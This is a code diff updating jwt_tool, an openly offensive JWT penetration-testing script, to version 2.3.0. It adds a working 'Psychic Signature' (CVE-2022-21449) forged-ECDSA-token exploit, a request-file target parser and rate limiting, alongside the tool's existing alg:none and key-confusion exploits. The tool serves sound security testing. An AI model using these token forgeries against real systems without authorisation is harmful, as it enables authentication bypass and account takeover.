@@ -1,13 +1,14 @@
 #!/usr/bin/env python3
+# -- coding: utf-8 --
 #
-# JWT_Tool version 2.2.6 (09_09_2022)
+# JWT_Tool version 2.3.0 (01_05_2025)
 # Written by Andy Tyler (@ticarpi)
 # Please use responsibly...
 # Software URL: https://github.com/ticarpi/jwt_tool
 # Web: https://www.ticarpi.com
 # Twitter: @ticarpi
 
-jwttoolvers = "2.2.6"
+# Imports
 import ssl
 import sys
 import os
@@ -18,10 +19,14 @@ import base64
 import json
 import random
 import argparse
+import time
 from datetime import datetime
 import configparser
 from http.cookies import SimpleCookie
 from collections import OrderedDict
+from urllib.parse import urljoin, urlsplit
+
+jwttoolvers = "2.3.0"
 
 try:
     from Cryptodome.Signature import PKCS1_v1_5, DSS, pss
@@ -59,6 +64,75 @@ except:
 # import colorama
 # colorama.init()
 
+requestInterval = 0.0
+nextRequestAt = 0.0
+
+
+def setRateLimit(rate):
+    global requestInterval, nextRequestAt
+    if rate <= 0:
+        raise ValueError("rate must be a positive integer")
+    requestInterval = 60.0 / rate
+    nextRequestAt = 0.0
+
+
+def waitForRateLimit():
+    global nextRequestAt
+    if requestInterval == 0:
+        return
+    now = time.monotonic()
+    if now < nextRequestAt:
+        time.sleep(nextRequestAt - now)
+    nextRequestAt = max(now, nextRequestAt) + requestInterval
+
+
+def parseRequestFile(requestPath, insecure=False):
+    with open(requestPath, "r", encoding="utf-8") as requestFile:
+        rawRequest = requestFile.read(1_048_577)
+    if len(rawRequest) > 1_048_576:
+        raise ValueError("request file exceeds 1 MiB")
+
+    headerBlock, separator, body = rawRequest.replace("\r\n", "\n").partition("\n\n")
+    lines = headerBlock.splitlines()
+    parts = lines[0].split() if lines else []
+    if len(parts) != 3 or parts[0] not in ("GET", "POST") or not parts[2].startswith("HTTP/"):
+        raise ValueError("request must start with a GET or POST HTTP request line")
+    method, target, _ = parts
+    host = None
+    cookies = []
+    headers = []
+    for line in lines[1:]:
+        if ":" not in line:
+            raise ValueError("malformed request header")
+        name, value = line.split(":", 1)
+        if not re.fullmatch(r"[A-Za-z0-9-]+", name):
+            raise ValueError("invalid request header name")
+        value = value.strip()
+        if name.lower() == "host":
+            host = value
+        elif name.lower() == "cookie":
+            cookies.append(value)
+        elif name.lower() != "user-agent":
+            headers.append(name + ": " + value)
+
+    if target.startswith("/") and not target.startswith("//"):
+        if not host:
+            raise ValueError("relative request target requires a Host header")
+        baseUrl = ("http" if insecure else "https") + "://" + host
+        parsedBase = urlsplit(baseUrl)
+        if not parsedBase.hostname or parsedBase.username or parsedBase.path:
+            raise ValueError("invalid Host header")
+        url = urljoin(baseUrl, target)
+    else:
+        parsedTarget = urlsplit(target)
+        if parsedTarget.scheme not in ("http", "https") or not parsedTarget.hostname or parsedTarget.username:
+            raise ValueError("invalid absolute request target")
+        url = target
+
+    if method == "GET" and separator and body:
+        raise ValueError("GET request body is unsupported")
+    return method, url, headers, "; ".join(cookies), body if separator else ""
+
 
 def cprintc(textval, colval):
     if not args.bare:
@@ -79,7 +153,7 @@ def createConfig():
     ecpubkeyName = path + "/jwttool_custom_public_EC.pem"
     jwksName = path + "/jwttool_custom_jwks.json"
     proxyHost = "127.0.0.1"
-    config = configparser.ConfigParser(allow_no_value=True)
+    config = configparser.ConfigParser(allow_no_value=True, delimiters=("=",))
     config.optionxform = str
     config["crypto"] = {
         "pubkey": pubkeyName,
@@ -125,7 +199,7 @@ def createConfig():
         fulljwks = json.dumps(jwksout, separators=(",", ":"), indent=4)
         with open(jwksName, "w") as test_jwks_out:
             test_jwks_out.write(fulljwks)
-        jwks_b64 = base64e(fulljwks.encode("ascii"))
+        jwks_b64 = base64.urlsafe_b64encode(fulljwks.encode("ascii"))
     config["services"] = {
         "jwt_tool_version": jwttoolvers,
         '# To disable the proxy option set this value to: False (no quotes). For Docker installations with a Windows host OS set this to: "host.docker.internal:8080"': None,
@@ -147,6 +221,7 @@ def createConfig():
         "# Set at runtime - changes here are ignored": None,
         "sigType": "",
         "targetUrl": "",
+        "rate": "",
         "cookies": "",
         "key": "",
         "keyList": "",
@@ -180,6 +255,7 @@ def createConfig():
 
 
 def sendToken(token, cookiedict, track, headertoken="", postdata=None):
+    waitForRateLimit()
     if not postdata:
         postdata = config["argvals"]["postData"]
     url = config["argvals"]["targetUrl"]
@@ -194,7 +270,7 @@ def sendToken(token, cookiedict, track, headertoken="", postdata=None):
         else:
             redirBool = False
         if config["services"]["proxy"] == "False":
-            if postdata:
+            if postdata or config["argvals"]["reqMode"] == "POST":
                 response = requests.post(
                     url,
                     data=postdata,
@@ -218,7 +294,7 @@ def sendToken(token, cookiedict, track, headertoken="", postdata=None):
                 "http": "http://" + config["services"]["proxy"],
                 "https": "http://" + config["services"]["proxy"],
             }
-            if postdata:
+            if postdata or config["argvals"]["reqMode"] == "POST":
                 response = requests.post(
                     url,
                     data=postdata,
@@ -246,6 +322,7 @@ def sendToken(token, cookiedict, track, headertoken="", postdata=None):
     except requests.exceptions.ProxyError as err:
         cprintc(
             "[ERROR] ProxyError - check proxy is up and not set to tamper with requests\n"
+            "(If proxy is not needed disable this with -np on the command line.)\n"
             + str(err),
             "red",
         )
@@ -270,7 +347,7 @@ def strip_dict_cookies(value):
     cookiestring = ""
     for item in value.split(";"):
         if re.search(
-            "eyJ[A-Za-z0-9_\/+-]*\.eyJ[A-Za-z0-9_\/+-]*\.[A-Za-z0-9._\/+-]*", item
+            r"eyJ[A-Za-z0-9_\/+-]*\.eyJ[A-Za-z0-9_\/+-]*\.[A-Za-z0-9._\/+-]*", item
         ):
             continue
         else:
@@ -285,7 +362,7 @@ def jwtOut(token, fromMod, desc=""):
     logID = "jwttool_" + hashlib.md5(idFrag.encode()).hexdigest()
     if config["argvals"]["targetUrl"] != "":
         curTargetUrl = config["argvals"]["targetUrl"]
-        p = re.compile("eyJ[A-Za-z0-9_\/+-]*\.eyJ[A-Za-z0-9_\/+-]*\.[A-Za-z0-9._\/+-]*")
+        p = re.compile(r"eyJ[A-Za-z0-9_\/+-]*\.eyJ[A-Za-z0-9_\/+-]*\.[A-Za-z0-9._\/+-]*")
 
         if config["argvals"]["headerloc"] == "cookies":
             cookietoken = p.subn(token, config["argvals"]["cookies"], 0)
@@ -435,6 +512,11 @@ def buildHead(alg, headerDict):
 def checkNullSig(contents):
     jwtNull = contents.decode() + "."
     return jwtNull
+
+
+def checkPsySig(headerDict, payloadDict):
+    newHead = buildHead("ES256", headerDict.copy())
+    return newHead + "." + base64e(payloadDict) + ".MAYCAQACAQA"
 
 
 def checkAlgNone(headerDict, payloadDict):
@@ -1006,8 +1088,8 @@ def buildJWKS(n, e, kid):
     newjwks["kty"] = "RSA"
     newjwks["kid"] = kid
     newjwks["use"] = "sig"
-    newjwks["e"] = str(e.decode("UTF-8"))
-    newjwks["n"] = str(n.decode("UTF-8").rstrip("="))
+    newjwks["e"] = e
+    newjwks["n"] = n
     return newjwks
 
 
@@ -1034,7 +1116,7 @@ def jwksGen(headerDict, payloadDict, jku, privKey, kid="jwt_tool"):
     except:
         cprintc("Invalid Private Key", "red")
         exit(1)
-    newSig = base64e(signature).decode("UTF-8").strip("=")
+    newSig = base64e(signature)
     jwksout = json.dumps(newjwks, separators=(",", ":"), indent=4)
     jwksbuild = {"keys": []}
     jwksbuild["keys"].append(newjwks)
@@ -1057,6 +1139,8 @@ def jwksEmbed(newheadDict, newpaylDict):
     newjwks = buildJWKS(n, e, config["customising"]["jwks_kid"])
     newHead["jwk"] = newjwks
     newHead["alg"] = "RS256"
+    if "kid" in newHead:
+        newHead["kid"] = "jwt_tool"
     key = privKey
     # key = RSA.importKey(privKey)
     newContents = genContents(newHead, newpaylDict)
@@ -1750,14 +1834,14 @@ def searchLog(logID):
                 logLine = logFile.readline()
         if qResult:
             qOutput = re.sub(
-                " - eyJ[A-Za-z0-9_\/+-]*\.eyJ[A-Za-z0-9_\/+-]*\.[A-Za-z0-9._\/+-]*",
+                r" - eyJ[A-Za-z0-9_\/+-]*\.eyJ[A-Za-z0-9_\/+-]*\.[A-Za-z0-9._\/+-]*",
                 "",
                 qResult,
             )
             qOutput = re.sub(logID + " - ", "", qOutput)
             try:
                 jwt = re.findall(
-                    "eyJ[A-Za-z0-9_\/+-]*\.eyJ[A-Za-z0-9_\/+-]*\.[A-Za-z0-9._\/+-]*",
+                    r"eyJ[A-Za-z0-9_\/+-]*\.eyJ[A-Za-z0-9_\/+-]*\.[A-Za-z0-9._\/+-]*",
                     qResult,
                 )[-1]
             except:
@@ -1794,10 +1878,12 @@ def scanModePlaybook():
     cprintc("\nLAUNCHING SCAN: JWT Attack Playbook", "magenta")
     origalg = headerDict["alg"]
     # No token
-    tmpCookies = config["argvals"]["cookies"]
+    tmpCookies = config["argvals"]["cookies"].replace("%", "%%")
     tmpHeader = config["argvals"]["header"]
     if config["argvals"]["headerloc"] == "cookies":
-        config["argvals"]["cookies"] = strip_dict_cookies(config["argvals"]["cookies"])
+        config["argvals"]["cookies"] = strip_dict_cookies(
+            config["argvals"]["cookies"].replace("%", "%%")
+        )
     elif config["argvals"]["headerloc"] == "headers":
         config["argvals"]["header"] = ""
     config["argvals"]["overridesub"] = "true"
@@ -1841,6 +1927,11 @@ def scanModePlaybook():
         jwtBlankPw,
         "Exploit: Blank password accepted in signature (-X b)",
         "This token can exploit a hard-coded blank password in the config",
+    )
+    jwtOut(
+        checkPsySig(headerDict, payloadDict),
+        "Exploit: 'Psychic Signature' accepted in ECDSA signing (-X p)",
+        "Testing if the ECDSA signing process can be fooled (CVE-2022-21449)",
     )
     # Exploit: null signature
     jwtNull = checkNullSig(contents)
@@ -2338,6 +2429,10 @@ def runExploits(headerDict, payloadDict):
             jwtNull = checkNullSig(contents)
             desc = "EXPLOIT: null signature\n(This will only be valid on unpatched implementations of JWT.)"
             jwtOut(jwtNull, "Exploit: Null signature", desc)
+        elif args.exploit == "p":
+            jwtPsy = checkPsySig(headerDict, payloadDict)
+            desc = "EXPLOIT: Psychic Signature (CVE-2022-21449)\n(This will only be valid on unpatched implementations of JWT.)"
+            jwtOut(jwtPsy, "Exploit: Psychic Signature (CVE-2022-21449)", desc)
         elif args.exploit == "b":
             key = ""
             newSig, newContents = signTokenHS(headerDict, payloadDict, key, 256)
@@ -2441,19 +2536,19 @@ def runActions(headerDict, payloadDict):
 def printLogo():
     print()
     print(
-        "   \x1b[48;5;24m \x1b[0m\x1b[48;5;24m \x1b[0m\x1b[48;5;24m \x1b[0m\x1b[48;5;24m \x1b[0m\x1b[48;5;24m \x1b[0m\ \x1b[48;5;24m \x1b[0m\x1b[48;5;24m \x1b[0m\      \x1b[48;5;24m \x1b[0m\x1b[48;5;24m \x1b[0m\ \x1b[48;5;24m \x1b[0m\x1b[48;5;24m \x1b[0m\x1b[48;5;24m \x1b[0m\x1b[48;5;24m \x1b[0m\x1b[48;5;24m \x1b[0m\x1b[48;5;24m \x1b[0m\x1b[48;5;24m \x1b[0m\x1b[48;5;24m \x1b[0m\  \x1b[48;5;24m \x1b[0m\x1b[48;5;24m \x1b[0m\x1b[48;5;24m \x1b[0m\x1b[48;5;24m \x1b[0m\x1b[48;5;24m \x1b[0m\x1b[48;5;24m \x1b[0m\x1b[48;5;24m \x1b[0m\x1b[48;5;24m \x1b[0m\                  \x1b[48;5;24m \x1b[0m\x1b[48;5;24m \x1b[0m\ "
+        "   \x1b[48;5;24m \x1b[0m\x1b[48;5;24m \x1b[0m\x1b[48;5;24m \x1b[0m\x1b[48;5;24m \x1b[0m\x1b[48;5;24m \x1b[0m\\ \x1b[48;5;24m \x1b[0m\x1b[48;5;24m \x1b[0m\\      \x1b[48;5;24m \x1b[0m\x1b[48;5;24m \x1b[0m\\ \x1b[48;5;24m \x1b[0m\x1b[48;5;24m \x1b[0m\x1b[48;5;24m \x1b[0m\x1b[48;5;24m \x1b[0m\x1b[48;5;24m \x1b[0m\x1b[48;5;24m \x1b[0m\x1b[48;5;24m \x1b[0m\x1b[48;5;24m \x1b[0m\\  \x1b[48;5;24m \x1b[0m\x1b[48;5;24m \x1b[0m\x1b[48;5;24m \x1b[0m\x1b[48;5;24m \x1b[0m\x1b[48;5;24m \x1b[0m\x1b[48;5;24m \x1b[0m\x1b[48;5;24m \x1b[0m\x1b[48;5;24m \x1b[0m\\                  \x1b[48;5;24m \x1b[0m\x1b[48;5;24m \x1b[0m\\ "
     )
     print(
-        "   \__\x1b[48;5;24m \x1b[0m\x1b[48;5;24m \x1b[0m |\x1b[48;5;24m \x1b[0m\x1b[48;5;24m \x1b[0m | \x1b[48;5;24m \x1b[0m\  \x1b[48;5;24m \x1b[0m\x1b[48;5;24m \x1b[0m |\__\x1b[48;5;24m \x1b[0m\x1b[48;5;24m \x1b[0m  __| \__\x1b[48;5;24m \x1b[0m\x1b[48;5;24m \x1b[0m  __|                 \x1b[48;5;24m \x1b[0m\x1b[48;5;24m \x1b[0m |"
+        "   \\__\x1b[48;5;24m \x1b[0m\x1b[48;5;24m \x1b[0m |\x1b[48;5;24m \x1b[0m\x1b[48;5;24m \x1b[0m | \x1b[48;5;24m \x1b[0m\\  \x1b[48;5;24m \x1b[0m\x1b[48;5;24m \x1b[0m |\\__\x1b[48;5;24m \x1b[0m\x1b[48;5;24m \x1b[0m  __| \\__\x1b[48;5;24m \x1b[0m\x1b[48;5;24m \x1b[0m  __|                 \x1b[48;5;24m \x1b[0m\x1b[48;5;24m \x1b[0m |"
     )
     print(
-        "      \x1b[48;5;24m \x1b[0m\x1b[48;5;24m \x1b[0m |\x1b[48;5;24m \x1b[0m\x1b[48;5;24m \x1b[0m |\x1b[48;5;24m \x1b[0m\x1b[48;5;24m \x1b[0m\x1b[48;5;24m \x1b[0m\ \x1b[48;5;24m \x1b[0m\x1b[48;5;24m \x1b[0m |   \x1b[48;5;24m \x1b[0m\x1b[48;5;24m \x1b[0m |       \x1b[48;5;24m \x1b[0m\x1b[48;5;24m \x1b[0m | \x1b[48;5;24m \x1b[0m\x1b[48;5;24m \x1b[0m\x1b[48;5;24m \x1b[0m\x1b[48;5;24m \x1b[0m\x1b[48;5;24m \x1b[0m\x1b[48;5;24m \x1b[0m\   \x1b[48;5;24m \x1b[0m\x1b[48;5;24m \x1b[0m\x1b[48;5;24m \x1b[0m\x1b[48;5;24m \x1b[0m\x1b[48;5;24m \x1b[0m\x1b[48;5;24m \x1b[0m\  \x1b[48;5;24m \x1b[0m\x1b[48;5;24m \x1b[0m |"
+        "      \x1b[48;5;24m \x1b[0m\x1b[48;5;24m \x1b[0m |\x1b[48;5;24m \x1b[0m\x1b[48;5;24m \x1b[0m |\x1b[48;5;24m \x1b[0m\x1b[48;5;24m \x1b[0m\x1b[48;5;24m \x1b[0m\\ \x1b[48;5;24m \x1b[0m\x1b[48;5;24m \x1b[0m |   \x1b[48;5;24m \x1b[0m\x1b[48;5;24m \x1b[0m |       \x1b[48;5;24m \x1b[0m\x1b[48;5;24m \x1b[0m | \x1b[48;5;24m \x1b[0m\x1b[48;5;24m \x1b[0m\x1b[48;5;24m \x1b[0m\x1b[48;5;24m \x1b[0m\x1b[48;5;24m \x1b[0m\x1b[48;5;24m \x1b[0m\\   \x1b[48;5;24m \x1b[0m\x1b[48;5;24m \x1b[0m\x1b[48;5;24m \x1b[0m\x1b[48;5;24m \x1b[0m\x1b[48;5;24m \x1b[0m\x1b[48;5;24m \x1b[0m\\  \x1b[48;5;24m \x1b[0m\x1b[48;5;24m \x1b[0m |"
     )
     print(
-        "      \x1b[48;5;24m \x1b[0m\x1b[48;5;24m \x1b[0m |\x1b[48;5;24m \x1b[0m\x1b[48;5;24m \x1b[0m \x1b[48;5;24m \x1b[0m\x1b[48;5;24m \x1b[0m \x1b[48;5;24m \x1b[0m\x1b[48;5;24m \x1b[0m\\\x1b[48;5;24m \x1b[0m\x1b[48;5;24m \x1b[0m |   \x1b[48;5;24m \x1b[0m\x1b[48;5;24m \x1b[0m |       \x1b[48;5;24m \x1b[0m\x1b[48;5;24m \x1b[0m |\x1b[48;5;24m \x1b[0m\x1b[48;5;24m \x1b[0m  __\x1b[48;5;24m \x1b[0m\x1b[48;5;24m \x1b[0m\ \x1b[48;5;24m \x1b[0m\x1b[48;5;24m \x1b[0m  __\x1b[48;5;24m \x1b[0m\x1b[48;5;24m \x1b[0m\ \x1b[48;5;24m \x1b[0m\x1b[48;5;24m \x1b[0m |"
+        "      \x1b[48;5;24m \x1b[0m\x1b[48;5;24m \x1b[0m |\x1b[48;5;24m \x1b[0m\x1b[48;5;24m \x1b[0m \x1b[48;5;24m \x1b[0m\x1b[48;5;24m \x1b[0m \x1b[48;5;24m \x1b[0m\x1b[48;5;24m \x1b[0m\\\x1b[48;5;24m \x1b[0m\x1b[48;5;24m \x1b[0m |   \x1b[48;5;24m \x1b[0m\x1b[48;5;24m \x1b[0m |       \x1b[48;5;24m \x1b[0m\x1b[48;5;24m \x1b[0m |\x1b[48;5;24m \x1b[0m\x1b[48;5;24m \x1b[0m  __\x1b[48;5;24m \x1b[0m\x1b[48;5;24m \x1b[0m\\ \x1b[48;5;24m \x1b[0m\x1b[48;5;24m \x1b[0m  __\x1b[48;5;24m \x1b[0m\x1b[48;5;24m \x1b[0m\\ \x1b[48;5;24m \x1b[0m\x1b[48;5;24m \x1b[0m |"
     )
     print(
-        "\x1b[48;5;24m \x1b[0m\x1b[48;5;24m \x1b[0m\   \x1b[48;5;24m \x1b[0m\x1b[48;5;24m \x1b[0m |\x1b[48;5;24m \x1b[0m\x1b[48;5;24m \x1b[0m\x1b[48;5;24m \x1b[0m\x1b[48;5;24m \x1b[0m  _\x1b[48;5;24m \x1b[0m\x1b[48;5;24m \x1b[0m\x1b[48;5;24m \x1b[0m\x1b[48;5;24m \x1b[0m |   \x1b[48;5;24m \x1b[0m\x1b[48;5;24m \x1b[0m |       \x1b[48;5;24m \x1b[0m\x1b[48;5;24m \x1b[0m |\x1b[48;5;24m \x1b[0m\x1b[48;5;24m \x1b[0m |  \x1b[48;5;24m \x1b[0m\x1b[48;5;24m \x1b[0m |\x1b[48;5;24m \x1b[0m\x1b[48;5;24m \x1b[0m |  \x1b[48;5;24m \x1b[0m\x1b[48;5;24m \x1b[0m |\x1b[48;5;24m \x1b[0m\x1b[48;5;24m \x1b[0m |"
+        "\x1b[48;5;24m \x1b[0m\x1b[48;5;24m \x1b[0m\\   \x1b[48;5;24m \x1b[0m\x1b[48;5;24m \x1b[0m |\x1b[48;5;24m \x1b[0m\x1b[48;5;24m \x1b[0m\x1b[48;5;24m \x1b[0m\x1b[48;5;24m \x1b[0m  _\x1b[48;5;24m \x1b[0m\x1b[48;5;24m \x1b[0m\x1b[48;5;24m \x1b[0m\x1b[48;5;24m \x1b[0m |   \x1b[48;5;24m \x1b[0m\x1b[48;5;24m \x1b[0m |       \x1b[48;5;24m \x1b[0m\x1b[48;5;24m \x1b[0m |\x1b[48;5;24m \x1b[0m\x1b[48;5;24m \x1b[0m |  \x1b[48;5;24m \x1b[0m\x1b[48;5;24m \x1b[0m |\x1b[48;5;24m \x1b[0m\x1b[48;5;24m \x1b[0m |  \x1b[48;5;24m \x1b[0m\x1b[48;5;24m \x1b[0m |\x1b[48;5;24m \x1b[0m\x1b[48;5;24m \x1b[0m |"
     )
     print(
         "\x1b[48;5;24m \x1b[0m\x1b[48;5;24m \x1b[0m |  \x1b[48;5;24m \x1b[0m\x1b[48;5;24m \x1b[0m |\x1b[48;5;24m \x1b[0m\x1b[48;5;24m \x1b[0m\x1b[48;5;24m \x1b[0m  / \\\x1b[48;5;24m \x1b[0m\x1b[48;5;24m \x1b[0m\x1b[48;5;24m \x1b[0m |   \x1b[48;5;24m \x1b[0m\x1b[48;5;24m \x1b[0m |       \x1b[48;5;24m \x1b[0m\x1b[48;5;24m \x1b[0m |\x1b[48;5;24m \x1b[0m\x1b[48;5;24m \x1b[0m |  \x1b[48;5;24m \x1b[0m\x1b[48;5;24m \x1b[0m |\x1b[48;5;24m \x1b[0m\x1b[48;5;24m \x1b[0m |  \x1b[48;5;24m \x1b[0m\x1b[48;5;24m \x1b[0m |\x1b[48;5;24m \x1b[0m\x1b[48;5;24m \x1b[0m |"
@@ -2462,12 +2557,12 @@ def printLogo():
         "\\\x1b[48;5;24m \x1b[0m\x1b[48;5;24m \x1b[0m\x1b[48;5;24m \x1b[0m\x1b[48;5;24m \x1b[0m\x1b[48;5;24m \x1b[0m\x1b[48;5;24m \x1b[0m  |\x1b[48;5;24m \x1b[0m\x1b[48;5;24m \x1b[0m  /   \\\x1b[48;5;24m \x1b[0m\x1b[48;5;24m \x1b[0m |   \x1b[48;5;24m \x1b[0m\x1b[48;5;24m \x1b[0m |       \x1b[48;5;24m \x1b[0m\x1b[48;5;24m \x1b[0m |\\\x1b[48;5;24m \x1b[0m\x1b[48;5;24m \x1b[0m\x1b[48;5;24m \x1b[0m\x1b[48;5;24m \x1b[0m\x1b[48;5;24m \x1b[0m\x1b[48;5;24m \x1b[0m  |\\\x1b[48;5;24m \x1b[0m\x1b[48;5;24m \x1b[0m\x1b[48;5;24m \x1b[0m\x1b[48;5;24m \x1b[0m\x1b[48;5;24m \x1b[0m\x1b[48;5;24m \x1b[0m  |\x1b[48;5;24m \x1b[0m\x1b[48;5;24m \x1b[0m |"
     )
     print(
-        " \______/ \__/     \__|   \__|\x1b[48;5;24m \x1b[0m\x1b[48;5;24m \x1b[0m\x1b[48;5;24m \x1b[0m\x1b[48;5;24m \x1b[0m\x1b[48;5;24m \x1b[0m\x1b[48;5;24m \x1b[0m\\__| \______/  \______/ \__|"
+        " \\______/ \\__/     \\__|   \\__|\x1b[48;5;24m \x1b[0m\x1b[48;5;24m \x1b[0m\x1b[48;5;24m \x1b[0m\x1b[48;5;24m \x1b[0m\x1b[48;5;24m \x1b[0m\x1b[48;5;24m \x1b[0m\\__| \\______/  \\______/ \\__|"
     )
     print(
         " \x1b[36mVersion "
         + jwttoolvers
-        + "          \x1b[0m      \______|             \x1b[36m@ticarpi\x1b[0m      "
+        + "          \x1b[0m      \\______|             \x1b[36m@ticarpi\x1b[0m      "
     )
     print()
 
@@ -2490,6 +2585,9 @@ if __name__ == "__main__":
         action="store",
         help="URL to send HTTP request to with new JWT",
     )
+    parser.add_argument("-r", "--request", help="HTTP request file to use as a target")
+    parser.add_argument("-rt", "--rate", type=int, help="Maximum requests per minute")
+    parser.add_argument("-i", "--insecure", action="store_true", help="Use HTTP for a relative request target")
     parser.add_argument(
         "-rc",
         "--cookies",
@@ -2536,7 +2634,7 @@ if __name__ == "__main__":
         "-X",
         "--exploit",
         action="store",
-        help="eXploit known vulnerabilities:\na = alg:none\nn = null signature\nb = blank password accepted in signature\ns = spoof JWKS (specify JWKS URL with -ju, or set in jwtconf.ini to automate this attack)\nk = key confusion (specify public key with -pk)\ni = inject inline JWKS",
+        help="eXploit known vulnerabilities:\na = alg:none\nn = null signature\nb = blank password accepted in signature\np = psychic signature accepted in ECDSA signing\ns = spoof JWKS (specify JWKS URL with -ju, or set in jwtconf.ini to automate this attack)\nk = key confusion (specify public key with -pk)\ni = inject inline JWKS",
     )
     parser.add_argument(
         "-ju",
@@ -2623,6 +2721,13 @@ if __name__ == "__main__":
         help="When parsing and printing, produce (slightly more) verbose output.",
     )
     args = parser.parse_args()
+    if args.rate is not None:
+        try:
+            setRateLimit(args.rate)
+        except ValueError as err:
+            parser.error(str(err))
+    if args.request and args.targeturl:
+        parser.error("--request and --targeturl cannot be used together")
     if not args.bare:
         printLogo()
     try:
@@ -2633,7 +2738,7 @@ if __name__ == "__main__":
         path = sys.path[0]
     logFilename = path + "/logs.txt"
     configFileName = path + "/jwtconf.ini"
-    config = configparser.ConfigParser()
+    config = configparser.ConfigParser(delimiters=("=",))
     if os.path.isfile(configFileName):
         config.read(configFileName)
     else:
@@ -2665,27 +2770,40 @@ if __name__ == "__main__":
     with open(path + "/null.txt", "w") as nullfile:
         pass
     findJWT = ""
+    if args.request:
+        try:
+            method, requestUrl, requestHeaders, requestCookies, requestBody = parseRequestFile(
+                args.request, args.insecure
+            )
+        except (OSError, ValueError) as err:
+            parser.error(str(err))
+        config["argvals"]["reqMode"] = method
+        args.targeturl = requestUrl
+        args.headers = requestHeaders + (args.headers or [])
+        args.cookies = "; ".join(part for part in (requestCookies, args.cookies) if part)
+        if args.postdata is None:
+            args.postdata = requestBody
     if args.targeturl:
         if args.cookies or args.headers or args.postdata:
             jwt_count = 0
             jwt_locations = []
 
             if args.cookies and re.search(
-                "eyJ[A-Za-z0-9_\/+-]*\.eyJ[A-Za-z0-9_\/+-]*\.[A-Za-z0-9._\/+-]*",
+                r"eyJ[A-Za-z0-9_\/+-]*\.eyJ[A-Za-z0-9_\/+-]*\.[A-Za-z0-9._\/+-]*",
                 args.cookies,
             ):
                 jwt_count += 1
                 jwt_locations.append("cookie")
 
             if args.headers and re.search(
-                "eyJ[A-Za-z0-9_\/+-]*\.eyJ[A-Za-z0-9_\/+-]*\.[A-Za-z0-9._\/+-]*",
+                r"eyJ[A-Za-z0-9_\/+-]*\.eyJ[A-Za-z0-9_\/+-]*\.[A-Za-z0-9._\/+-]*",
                 str(args.headers),
             ):
                 jwt_count += 1
                 jwt_locations.append("headers")
 
             if args.postdata and re.search(
-                "eyJ[A-Za-z0-9_\/+-]*\.eyJ[A-Za-z0-9_\/+-]*\.[A-Za-z0-9._\/+-]*",
+                r"eyJ[A-Za-z0-9_\/+-]*\.eyJ[A-Za-z0-9_\/+-]*\.[A-Za-z0-9._\/+-]*",
                 str(args.postdata),
             ):
                 jwt_count += 1
@@ -2701,7 +2819,7 @@ if __name__ == "__main__":
             if args.cookies:
                 try:
                     if re.search(
-                        "eyJ[A-Za-z0-9_\/+-]*\.eyJ[A-Za-z0-9_\/+-]*\.[A-Za-z0-9._\/+-]*",
+                        r"eyJ[A-Za-z0-9_\/+-]*\.eyJ[A-Za-z0-9_\/+-]*\.[A-Za-z0-9._\/+-]*",
                         args.cookies,
                     ):
                         config["argvals"]["headerloc"] = "cookies"
@@ -2712,7 +2830,7 @@ if __name__ == "__main__":
             if args.headers:
                 try:
                     if re.search(
-                        "eyJ[A-Za-z0-9_\/+-]*\.eyJ[A-Za-z0-9_\/+-]*\.[A-Za-z0-9._\/+-]*",
+                        r"eyJ[A-Za-z0-9_\/+-]*\.eyJ[A-Za-z0-9_\/+-]*\.[A-Za-z0-9._\/+-]*",
                         str(args.headers),
                     ):
                         config["argvals"]["headerloc"] = "headers"
@@ -2723,7 +2841,7 @@ if __name__ == "__main__":
             if args.postdata:
                 try:
                     if re.search(
-                        "eyJ[A-Za-z0-9_\/+-]*\.eyJ[A-Za-z0-9_\/+-]*\.[A-Za-z0-9._\/+-]*",
+                        r"eyJ[A-Za-z0-9_\/+-]*\.eyJ[A-Za-z0-9_\/+-]*\.[A-Za-z0-9._\/+-]*",
                         str(args.postdata),
                     ):
                         config["argvals"]["headerloc"] = "postdata"
@@ -2737,7 +2855,7 @@ if __name__ == "__main__":
 
             try:
                 findJWT = re.search(
-                    "eyJ[A-Za-z0-9_\/+-]*\.eyJ[A-Za-z0-9_\/+-]*\.[A-Za-z0-9._\/+-]*",
+                    r"eyJ[A-Za-z0-9_\/+-]*\.eyJ[A-Za-z0-9_\/+-]*\.[A-Za-z0-9._\/+-]*",
                     searchString,
                 )[0]
             except:
@@ -2767,10 +2885,10 @@ if __name__ == "__main__":
         else:
             config["argvals"]["scanMode"] = args.mode
     if args.exploit:
-        if args.exploit not in ["a", "n", "b", "s", "i", "k"]:
+        if args.exploit not in ["a", "n", "b", "s", "i", "k", "p"]:
             parser.print_usage()
             cprintc(
-                "\nPlease choose an exploit (e.g. -X a):\na = alg:none\nn = null signature\nb = blank password accepted in signature\ns = spoof JWKS (specify JWKS URL with -ju, or set in jwtconf.ini to automate this attack)\nk = key confusion (specify public key with -pk)\ni = inject inline JWKS",
+                "\nPlease choose an exploit (e.g. -X a):\na = alg:none\nn = null signature\nb = blank password accepted in signature\np = psychic signature accepted in ECDSA signing\ns = spoof JWKS (specify JWKS URL with -ju, or set in jwtconf.ini to automate this attack)\nk = key confusion (specify public key with -pk)\ni = inject inline JWKS",
                 "red",
             )
             exit(1)
@@ -2801,7 +2919,7 @@ if __name__ == "__main__":
     if args.targeturl:
         config["argvals"]["targetUrl"] = args.targeturl.replace("%", "%%")
     if args.cookies:
-        config["argvals"]["cookies"] = args.cookies
+        config["argvals"]["cookies"] = args.cookies.replace("%", "%%")
     if args.headers:
         config["argvals"]["header"] = str(args.headers)
     if args.dict:
@@ -2827,7 +2945,7 @@ if __name__ == "__main__":
     if args.headervalue:
         config["argvals"]["headervalue"] = str(args.headervalue)
     if args.postdata:
-        config["argvals"]["postData"] = args.postdata
+        config["argvals"]["postData"] = args.postdata.replace("%", "%%")
     if args.canaryvalue:
         config["argvals"]["canaryvalue"] = args.canaryvalue
     if args.noproxy:
@@ -2919,15 +3037,15 @@ if __name__ == "__main__":
                     )
                 injectOut(newheadDict, newpaylDict)
                 nextVal = valLst.readline()
-        exit(1)
+        exit(0)
     else:
         if not args.mode:
             injectOut(newheadDict, newpaylDict)
-            exit(1)
+            exit(0)
     if args.mode:
         if not config["argvals"]["targeturl"] and not args.bare:
             cprintc("No target secified (-t), cannot scan offline.", "red")
             exit(1)
         runScanning()
     runActions(newheadDict, newpaylDict)
-    exit(1)
+    exit(0)
